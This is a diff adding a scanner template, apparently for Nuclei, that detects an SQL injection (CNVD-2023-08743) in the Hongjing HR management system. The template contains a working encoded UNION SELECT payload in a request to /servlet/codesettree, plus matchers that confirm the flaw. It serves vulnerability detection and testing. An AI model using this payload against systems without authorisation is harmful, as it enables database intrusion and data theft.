@@ -1,0 +1,27 @@
+id: CNVD-2023-08743
+info:
+  name: Hongjing Human Resource Management System - SQL Injection
+  severity: critical
+  tags:
+  - cnvd2023
+  - cnvd
+  - hongjing
+  - hcm
+  - sqli
+  - vuln
+requests:
+- raw:
+  - 'GET /servlet/codesettree?flag=c&status=1&codesetid=1&parentid=-1&categories=~31~27~20union~20all~20select~20~27hongjing~27~2c~40~40version~2d~2d
+    HTTP/1.1
+
+    Host: {{Hostname}}
+
+    '
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - status_code == 200
+    - contains(header,"text/xml")
+    - contains_all(body,"TreeNode id=\"hongjing","SQL Server")
+    condition: and
